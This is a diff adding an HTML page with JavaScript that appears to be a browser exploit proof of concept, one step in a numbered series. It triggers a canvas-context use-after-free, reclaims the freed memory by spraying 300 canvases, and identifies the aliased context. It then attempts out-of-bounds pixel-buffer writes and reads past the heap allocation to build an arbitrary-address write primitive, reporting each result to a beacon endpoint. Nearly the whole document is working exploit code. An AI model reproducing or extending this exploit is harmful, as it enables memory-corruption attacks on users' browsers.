@@ -1,0 +1,130 @@
+<!--
+  p818v1 — arbitrary-offset write/read via the shared pixel backing
+  (p817 confirmed raw-byte channel), 14.23 guide shell.
+
+  Base: p812 aliasing staleCtx <-> alias share ONE pixel backing buffer
+  generically; p817 measured bytes cross; this p818 measures...
+
+    T1. putImageData OUT-OF-RANGE x/y offsets: does the canvas engine
+        clamp or blindly write at requested offset? A successful OOB
+        write lands BYTES past the backing = arbitrary-address write
+        candidate via pixel-buffer overflow.
+    T2. The same via getImageData on the OOB location — the read side.
+    T3. Non-crossing pixel R/W at different y: is the vertical stride
+        exposed (row pitch) cross-readable?
+    T4. Attempt a near-heap OOB probe: SRC putImageData at high x
+        (just past the region) then read that same address via the
+        other side's getImageData: if bytes match, bit-exact channel
+        confirmed beyond the declared region.
+
+  The p817 buffer is the canvas backing of the pair (48x1 = 192B).
+  OOB x=48 puts us right past the end, in the heap.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p818v1 - pixel-buffer OOB write/read attempt</title></head>
+<body><pre id="out">p818v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P818-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p818v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* T1: OOB putImageData: canvas is 48x1 — try putImageData at x=48
+     (one pixel past the end). If exact bytes survive to the other
+     side's read, the engine wrote OOB in the shared backing. */
+  var c2=document.createElement('canvas'); c2.width=4; c2.height=1;
+  var c2x=c2.getContext('2d');
+  try{
+    c2x.fillStyle='#3E5F70'; c2x.fillRect(0,0,4,1);
+    var id = c2x.getImageData(0,0,4,1);
+    bk('T1','injected bytes '+Array.prototype.map.call(id.data,
+       function(b){return ('0'+b.toString(16)).slice(-2);}).join(''));
+    try{
+      staleCtx.putImageData(id, 48, 0);   // x=48 = exactly past the end
+      bk('T1','putImageData(OOB x=48) call survived');
+    }catch(e){bk('T1-ERR','OOB putImageData threw: '+e.message);}
+  }catch(e){bk('T1-ERR','paint-stage: '+e.message);}
+
+  /* T2: the OOB read attempt from the OTHER ctx: read in a way that
+     crosses the buffer boundary. Note the canvas is 48x1, so any
+     y>=1 is out of declared range; we test x in [44..56] at y=0
+     via a wider readback to see clamping behavior. */
+  try{
+    // intentionally read wide (clamped) — the OOB write result itself
+    // cannot be read by getImageData if the read path clamps.
+    var wide = staleCtx.getImageData(0,0,48,2);   // y=2 out of range!
+    bk('T2','wide-read h=2 (clamped to h=1?) data-length='+wide.data.length);
+    var lo='', hi='';
+    for (var j=0;j<8;j++) lo += ('0'+wide.data[j].toString(16)).slice(-2);
+    var stride = wide.width*4;
+    for (var k=0;k<8;k++) hi += ('0'+wide.data[stride+k].toString(16)).slice(-2);
+    bk('T2','row0[0..7]='+lo+' row1[0..7]='+hi+(wide.data.length>96?'  (longer than 1 row! OOB-read candidate)':''));
+  }catch(e){bk('T2-ERR','wide-read threw: '+e.message);}
+
+  /* T3: OOB y-write via putImageData at y=1 (row pitch probe) */
+  try{
+    var id3 = c2x.getImageData(0,0,4,1);
+    try{
+      staleCtx.putImageData(id3, 0, 1);
+      bk('T3','putImageData(OOB y=1) call survived');
+    }catch(e){bk('T3-ERR','OOB y putImageData threw: '+e.message);}
+    // read back row1 if T2's wide-read actually reads further rows
+    var wide2 = staleCtx.getImageData(0,0,48,2);
+    var s1='';
+    for (var k2=0;k2<8;k2++) s1 += ('0'+wide2.data[wide2.width*4+k2].toString(16)).slice(-2);
+    bk('T3','row1-after-y-write='+s1);
+  }catch(e){bk('T3-ERR','row1-stage: '+e.message);}
+
+  /* T4: sanity: prove non-OOB still valid after all this */
+  try{
+    var id4 = staleCtx.getImageData(0,0,4,1);
+    var hex4='';
+    for (var j4=0;j4<8;j4++) hex4 += ('0'+id4.data[j4].toString(16)).slice(-2);
+    bk('T4','in-bounds read after all OOB attempts: '+hex4);
+  }catch(e){bk('T4-ERR',e.message);}
+
+  bk('DONE','p818 v1 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
